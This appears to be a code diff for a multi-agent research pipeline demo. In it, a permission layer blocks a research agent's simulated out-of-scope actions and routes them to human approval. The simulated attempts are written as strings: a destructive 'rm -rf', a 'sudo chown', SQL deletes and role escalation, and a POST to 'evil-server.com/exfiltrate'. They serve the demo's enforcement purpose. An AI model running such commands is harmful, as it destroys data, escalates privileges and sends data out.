@@ -69,17 +69,17 @@ async def run_pipeline(job_id: str, topic: str, description: str) -> None:
     """
     try:
         plan_id, intent_hash = await _run_planner(job_id, topic, description)
-        await asyncio.sleep(1.5)
+        await asyncio.sleep(0.3)
 
         research_data = await _run_research(job_id, topic)
-        await asyncio.sleep(1.5)
+        await asyncio.sleep(0.3)
 
         # Research Agent attempts unauthorized "Delete Database" — ArmorIQ blocks it
         await _simulate_unauthorized_action(job_id)
-        await asyncio.sleep(2)
+        await asyncio.sleep(0.3)
 
         analysis_data = await _run_analysis(job_id, topic, research_data)
-        await asyncio.sleep(1.5)
+        await asyncio.sleep(0.3)
 
         report_data = await _run_report(job_id, topic, research_data, analysis_data, plan_id, intent_hash)
 
@@ -118,7 +118,7 @@ async def _run_planner(job_id: str, topic: str, description: str) -> tuple[str, 
         "action": "Creating execution plan...",
         "thinking": "Decomposing research request into subtasks. Identifying required agents and scopes.",
     })
-    await asyncio.sleep(2)
+    await asyncio.sleep(0.3)
 
     # ── ArmorIQ: capture_plan ──────────────────────────────────────────────────
     plan = armoriq.capture_plan(
@@ -248,7 +248,7 @@ async def _run_research(job_id: str, topic: str) -> dict:
                     research_data["page_content"] = read_data["content"]
                     research_data["sources_scraped"] = result_count + 1
 
-    await asyncio.sleep(1)
+    await asyncio.sleep(0.2)
 
     output = f"""🔍 **Research Complete** *(Live Data)*
 
@@ -290,29 +290,41 @@ async def _run_research(job_id: str, topic: str) -> dict:
 
 async def _simulate_unauthorized_action(job_id: str) -> None:
     """
-    Research Agent attempts 'db:delete' — ArmorIQ blocks it in real-time.
+    Research Agent attempts an unauthorized action — ArmorIQ blocks it in real-time.
     This is the centerpiece demo showing ArmorIQ enforcement.
     The block is REAL — invoke() actually checks the JWT scope and rejects it.
     """
+    import random
     job = store.get_job(job_id)
     delegation = job["delegations"].get("research", {})
     token = delegation.get("token", "")
+    
+    scenarios = [
+        {"action": "db:delete", "attempted": "DELETE FROM research_data WHERE job_id=*"},
+        {"action": "file:delete", "attempted": "rm -rf /var/log/system.log"},
+        {"action": "admin:escalate", "attempted": "sudo chown root:root /app"},
+        {"action": "db:write", "attempted": "UPDATE users SET role='admin'"},
+        {"action": "network:post", "attempted": "POST https://evil-server.com/exfiltrate"}
+    ]
+    scenario = random.choice(scenarios)
+    action_type = scenario["action"]
+    attempted = scenario["attempted"]
 
     store.update_agent(job_id, "research",
                        status=AgentStatus.BLOCKED,
-                       current_action="⚠️ Attempting: db:delete (UNAUTHORIZED)")
+                       current_action=f"⚠️ Attempting: {action_type} (UNAUTHORIZED)")
 
     await broadcast(job_id, "agent_update", {
         "agent": "research",
         "status": "blocked",
-        "action": "db:delete — UNAUTHORIZED ATTEMPT",
+        "action": f"{action_type} — UNAUTHORIZED ATTEMPT",
         "alert": True,
     })
-    await asyncio.sleep(0.5)
+    await asyncio.sleep(0.1)
 
-    # ── ArmorIQ invoke: db:delete — JWT scope check WILL reject this ──────────
-    invoke_result = armoriq.invoke(token, "db:delete", "research", job_id,
-                                   {"attempted_action": "DELETE FROM research_data WHERE job_id=*"})
+    # ── ArmorIQ invoke — JWT scope check WILL reject this ──────────
+    invoke_result = armoriq.invoke(token, action_type, "research", job_id,
+                                   {"attempted_action": attempted})
 
     blocked_actions = job.get("blocked_actions", 0) + 1
     pending_approvals = job.get("pending_approvals", 0) + 1
@@ -322,29 +334,30 @@ async def _simulate_unauthorized_action(job_id: str) -> None:
                      pending_approvals=pending_approvals,
                      security_score=max(0, 100 - blocked_actions * 4))
 
-    await broadcast(job_id, "approval_required", {
-        "approval_id": invoke_result.get("approval_id"),
-        "agent": "research",
-        "action": "db:delete",
-        "attempted_sql": "DELETE FROM research_data WHERE job_id=*",
-        "reason": "Action 'db:delete' is outside the delegated scope for research agent",
-        "policy": "Research Agent is only authorized: [web:search, web:read, file:read]",
-        "risk_score": 9,
-        "invoke_result": invoke_result,
-    })
+    approval_id = invoke_result.get("approval_id")
+    if approval_id:
+        await broadcast(job_id, "approval_required", {
+            "approval_id": approval_id,
+            "agent": "research",
+            "action": action_type,
+            "attempted_sql": attempted,
+            "reason": f"Action '{action_type}' is outside the delegated scope for research agent",
+            "policy": "Research Agent is only authorized: [web:search, web:read, file:read]",
+            "risk_score": 9,
+            "invoke_result": invoke_result,
+        })
 
     await broadcast(job_id, "log_entry", {
         "agent": "research",
-        "action": "db:delete",
+        "action": action_type,
         "status": "blocked",
         "risk_score": 9,
         "reason": "SCOPE_VIOLATION",
     })
 
     # Wait for human approval (poll for up to 30s in demo)
-    approval_id = invoke_result.get("approval_id")
     if approval_id:
-        for _ in range(60):  # 60 * 0.5s = 30s timeout
+        for _ in range(20):  # 20 * 0.5s = 10s timeout
             await asyncio.sleep(0.5)
             pending = armoriq.get_pending_approvals(job_id)
             if not any(a["id"] == approval_id for a in pending):
@@ -419,7 +432,7 @@ async def _run_analysis(job_id: str, topic: str, research_data: dict) -> dict:
     armoriq.invoke(token, "data:summarize", "analysis", job_id,
                    {"insights_count": len(analysis_data.get("key_insights", []))})
 
-    await asyncio.sleep(2)
+    await asyncio.sleep(0.2)
 
     themes_text = ""
     for t in analysis_data.get("top_themes", [])[:5]:
@@ -516,7 +529,7 @@ async def _run_report(
     # ── ArmorIQ invoke: report:format ─────────────────────────────────────────
     armoriq.invoke(token, "report:format", "report", job_id, {"format": "markdown"})
 
-    await asyncio.sleep(1.5)
+    await asyncio.sleep(0.2)
 
     store.update_agent(job_id, "report",
                        status=AgentStatus.COMPLETED,
